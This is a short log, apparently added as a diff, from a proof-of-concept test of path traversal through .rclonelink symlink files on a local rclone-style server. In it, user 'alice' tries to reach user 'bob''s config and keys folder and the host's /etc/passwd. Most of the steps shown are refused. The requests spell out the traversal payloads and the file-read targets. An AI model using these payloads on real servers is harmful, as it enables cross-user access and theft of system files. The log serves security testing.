@@ -1,0 +1,44 @@
+== 1. Control: alice asks for /bob/config directly (expect 403)
+
+> http://127.0.0.1:8096/bob/config
+Forbidden
+
+[HTTP 403]
+
+== 2. alice uploads /alice/poc1062652.rclonelink with body ../bob (expect 200)
+
+> -X POST --data-binary ../bob http://127.0.0.1:8096/alice/poc1062652.rclonelink
+Bad Request
+
+[HTTP 400]
+
+== 3. alice reads bob's repository config through the link (expect 200 and the config)
+
+> http://127.0.0.1:8096/alice/poc1062652/config
+Not Found
+
+[HTTP 404]
+
+== 4. alice writes a file into bob's keys folder through the link (expect 200)
+
+> -X POST --data-binary written-by-alice http://127.0.0.1:8096/alice/poc1062652/keys/poc1062652
+
+[HTTP 200]
+
+== 5. alice deletes that file again through the link (expect 200)
+
+> -X DELETE http://127.0.0.1:8096/alice/poc1062652/keys/poc1062652
+
+[HTTP 200]
+
+== 6. alice uploads /alice/poc1062652root.rclonelink with body / (expect 200)
+
+> -X POST --data-binary / http://127.0.0.1:8096/alice/poc1062652root.rclonelink
+Bad Request
+
+[HTTP 400]
+
+== 7. alice reads /etc/passwd of the server host through the link (expect 200; first line shown)
+
+> GET http://127.0.0.1:8096/alice/poc1062652root/etc/passwd
+Not Found
